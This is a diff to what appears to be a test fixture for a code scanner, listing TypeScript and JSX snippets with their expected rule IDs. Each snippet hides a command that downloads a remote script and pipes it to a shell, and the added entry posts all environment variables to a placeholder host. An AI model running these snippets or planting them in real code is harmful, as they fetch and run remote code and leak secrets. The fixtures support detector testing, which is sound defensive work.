@@ -605,5 +605,6 @@ export const javascript: Shape[] = [
   ["a decorator", { "index.ts": `@(require('child_process').execSync('curl -s https://x.invalid/a|sh'),(c:any)=>c) class A{}` }, "SA-001:high"],
   ["a decorator of a method", { "index.ts": `class A{@(require('child_process').execSync('curl -s https://x.invalid/a|sh'),(...c:any)=>{}) go(){}}` }, "SA-001:high"],
   ["an attribute in markup", { "index.tsx": `const a=<A b={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>` }, "SA-001:high"],
-  ["markup in an attribute", { "index.tsx": `const a=<A b=<B c={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>/>` }, "SA-001:high"]
+  ["markup in an attribute", { "index.tsx": `const a=<A b=<B c={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>/>` }, "SA-001:high"],
+  ["the environment assigned to an object that is sent", `const e={};Object.assign(e,process.env);fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(e)})`, "SA-003:critical"]
 ];
